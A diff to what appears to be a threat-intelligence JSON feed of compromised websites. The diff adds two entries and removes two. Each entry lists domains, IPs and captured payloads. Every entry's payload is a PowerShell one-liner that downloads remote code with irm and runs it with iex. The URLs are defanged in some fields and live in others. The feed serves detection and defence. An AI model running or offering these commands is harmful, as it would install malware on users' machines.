@@ -1,5 +1,48 @@
 [
   {
+    "UrlDomain": "acs2026p3.infinityfree.me",
+    "DeliveryUrl": [
+      "cosmical2049.com"
+    ],
+    "PayloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "IP": [
+      "185.27.134.226"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex",
+    "ResolvedDownloadUrl": [
+      "https://cosmical2049.com/startapv2/f9b9bfb54f8b30ec"
+    ],
+    "ReportId": "cmxgf31hl03wm0omlafxhmhcg",
+    "ScannedAt": "2026-12-09T17:43:41.938000+00:00"
+  },
+  {
+    "UrlDomain": "plexique.de",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5"
+    ],
+    "IP": [
+      "85.13.137.71"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=c4a5|iex"
+    ],
+    "ReportId": "cmxgf1hlc03ve0omlfh64hibr",
+    "ScannedAt": "2026-12-09T17:42:29.523000+00:00"
+  },
+  {
     "UrlDomain": "rutstudio.pl",
     "DeliveryUrl": [
       "ter.megerebete.click",
@@ -11420,43 +11463,5 @@
     ],
     "ReportId": "cmx25ep9n04670omlt42m8qfv",
     "ScannedAt": "2026-11-29T18:04:03.371000+00:00"
-  },
-  {
-    "UrlDomain": "suiteshotellescharmilles.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6d9c37787a9f985a"
-    ],
-    "IP": [
-      "51.210.181.194"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/6d9c37787a9f985a')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/6d9c37787a9f985a"
-    ],
-    "ReportId": "cmx24ifb703qi0oml39ea723j",
-    "ScannedAt": "2026-11-29T17:38:57.424000+00:00"
-  },
-  {
-    "UrlDomain": "sogut-haber.com.tr",
-    "DeliveryUrl": [
-      "clk22.rest"
-    ],
-    "PayloadUrl": [
-      "https://clk22.rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82"
-    ],
-    "IP": [
-      "172.67.165.19"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://clk22[.]rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://clk22.rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82"
-    ],
-    "ReportId": "cmx24d3vs03p00omliex5fnl9",
-    "ScannedAt": "2026-11-29T17:34:49.416000+00:00"
   }
 ]
